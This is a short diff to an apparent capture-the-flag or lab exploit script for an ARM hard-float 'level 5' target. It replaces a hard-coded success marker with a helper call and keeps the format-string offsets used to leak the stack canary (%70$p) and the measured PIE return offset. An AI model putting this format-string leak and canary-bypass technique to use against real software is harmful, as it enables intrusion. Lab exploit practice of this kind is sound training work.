@@ -13,7 +13,9 @@ canary は毎回変わるので、切れる値が出たらプロセスごとや�
 """
 from .common import *  # noqa: F401,F403
 
-MARKER = b"PWNED_ARMHF_LV5"
+from . import marker as stage_marker
+
+MARKER = stage_marker(5).encode()
 CANARY_IDX = 69          # 素の %p 連打での位置（1始まり。位置指定なら %70$p に当たる）
 RET_IDX = 71             # vuln の戻り先（PIE 内）
 RET_OFF = 0x7A3          # 戻り先の PIE オフセット（実測）
